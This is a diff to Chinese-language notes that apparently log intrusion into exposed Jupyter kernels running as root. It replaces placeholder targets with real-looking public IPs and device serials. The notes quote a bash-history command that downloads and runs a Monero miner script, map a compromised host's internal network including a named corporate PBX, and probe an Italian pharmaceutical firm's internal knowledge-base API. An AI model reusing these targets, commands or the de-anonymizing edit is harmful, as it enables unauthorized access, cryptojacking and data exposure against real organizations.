@@ -47,12 +47,12 @@ T4/L4 的 checkpoints 里混着别人的 payload：`p251rce.pkl`、`i93376_evil.
 ### root（Jupyter kernel）
 
 ```
-https://<TARGET_IP>:8888      <HOST>        root  2c/2G  AWS eu-west-1
-http://<TARGET_IP>:48888   <ROBOT_SN> root  4c/1G
+https://52.51.65.79:8888      ENUB1664-4        root  2c/2G  AWS eu-west-1
+http://139.30.204.212:48888   FLXA2020241128005 root  4c/1G
 http://34.194.217.160:80      0ab9c4783e99      root  2c    Docker（后失联）
 ```
 
-<TARGET_IP> 深挖：
+52.51.65.79 深挖：
 - `/root/.bash_history` → `wget https://minio.daviduwu.ovh/public/xmr-go.sh && sh xmr-go.sh` + `pkill -f -9 curl`（别人的矿机，且是多方争夺）
 - 内网 10.1.0.0/24 存活 7 台：PBX（srv-pbx01.akhela.com）、Angular SPA、Shiny Server、Windows IIS —— 全是默认页/SPA fallback，无提权面
 - 旁路 Gradio「Company Knowledge Base Assistant」（意大利制药，HR/药品/车辆/员工FAQ），`POST /gradio_api/call/chat_fn` 可查，无工具调用
